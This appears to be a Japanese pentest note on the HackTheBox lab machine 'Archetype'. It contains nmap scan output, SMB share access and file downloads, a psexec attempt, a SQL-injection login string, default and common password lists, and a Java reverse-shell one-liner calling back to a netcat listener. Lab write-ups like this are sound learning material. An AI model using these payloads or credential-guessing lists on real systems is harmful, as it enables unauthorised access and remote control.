@@ -1,0 +1,165 @@
+# Machine - Archetype
+
+イントロのマシン
+
+
+## port scan
+
+#ポート135 : #msrpc
+#ポート139 : #NetBIOS 
+#ポート445 : #SMB
+#ポート1433:  #mf-sql-s Microsoft SQL Server
+
+```text
+└─$ nmap -sV -sC -Pn 10.129.45.139
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2021-11-18 22:15 EST
+Nmap scan report for 10.129.45.139
+Host is up (0.86s latency).
+Not shown: 996 closed ports
+PORT     STATE SERVICE      VERSION
+135/tcp  open  msrpc        Microsoft Windows RPC
+139/tcp  open  netbios-ssn  Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds Windows Server 2019 Standard 17763 microsoft-ds
+1433/tcp open  ms-sql-s     Microsoft SQL Server 2017 14.00.1000.00; RTM
+| ms-sql-ntlm-info: 
+|   Target_Name: ARCHETYPE
+|   NetBIOS_Domain_Name: ARCHETYPE
+|   NetBIOS_Computer_Name: ARCHETYPE
+|   DNS_Domain_Name: Archetype
+|   DNS_Computer_Name: Archetype
+|_  Product_Version: 10.0.17763
+| ssl-cert: Subject: commonName=SSL_Self_Signed_Fallback
+| Not valid before: 2021-11-19T03:12:45
+|_Not valid after:  2051-11-19T03:12:45
+|_ssl-date: 2021-11-19T03:19:29+00:00; +2s from scanner time.
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+|_clock-skew: mean: 1h36m02s, deviation: 3h34m42s, median: 1s
+| ms-sql-info: 
+|   10.129.45.139:1433: 
+|     Version: 
+|       name: Microsoft SQL Server 2017 RTM
+|       number: 14.00.1000.00
+|       Product: Microsoft SQL Server 2017
+|       Service pack level: RTM
+|       Post-SP patches applied: false
+|_    TCP port: 1433
+| smb-os-discovery: 
+|   OS: Windows Server 2019 Standard 17763 (Windows Server 2019 Standard 6.3)
+|   Computer name: Archetype
+|   NetBIOS computer name: ARCHETYPE\x00
+|   Workgroup: WORKGROUP\x00
+|_  System time: 2021-11-18T19:18:42-08:00
+| smb-security-mode: 
+|   account_used: guest
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+| smb2-security-mode: 
+|   2.02: 
+|_    Message signing enabled but not required
+| smb2-time: 
+|   date: 2021-11-19T03:18:41
+|_  start_date: N/A
+
+
+```
+
+## Access
+
+
+MySQLに繋いでみる。
+```text
+$mysql -u root -h 10.129.182.210
+```
+
+
+SMBに繋いでみる。
+```text
+┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
+└──╼ $smbclient -L 10.129.185.108 
+Enter WORKGROUP\htb-meruneru's password: 
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	ADMIN$          Disk      Remote Admin
+	C$              Disk      Default share
+	IPC$            IPC       Remote IPC
+	WorkShares      Disk     
+
+┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
+└──╼ $smbclient  //10.129.185.108/WorkShares
+Enter WORKGROUP\htb-meruneru's password: 
+Try "help" to get a list of possible commands.
+smb: \> 
+smb: \> ls
+  .                                   D        0  Mon Mar 29 08:22:01 2021
+  ..                                  D        0  Mon Mar 29 08:22:01 2021
+  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
+  James.P                             D        0  Thu Jun  3 08:38:03 2021
+
+smb: \> get Amy.J\worknotes.txt 
+getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
+smb: \> get James.P\flag.txt 
+getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
+smb: \> 
+
+```
+
+#impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
+
+```text
+┌──(kali㉿kali)-[~/tool/impacket]
+└─$ psexec.py administrator:@10.129.59.146
+                                                       
+```
+
+ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
+```text
+username: admin '#
+password: tekitou
+```
+
+ブラウザにログインして、それっぽいID/PWで試し見る
+```text
+admin:admin
+guest:guest
+user:user
+root:root
+administrator:password
+```
+
+[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
+```text
+123456
+123456789
+qwerty
+password
+12345
+qwerty123
+1q2w3e
+12345678
+111111
+1234567890
+```
+
+Reverse shellを試してみる。
+ローカルマシン側で #netcat でリッスンさせる。
+```text
+//ローカルマシン
+$ nc -lnvp 8000
+```
+[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
+
+
+```text
+String host="10.0.0.1";
+int port=8000;
+String cmd="/bin/bash";
+Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+```
+
+ソフトバージョンをもとに、github等で脆弱性まとめがないか探してみる。
+ついでに、mfsconsole関連で攻撃方法がないか調べてみる。
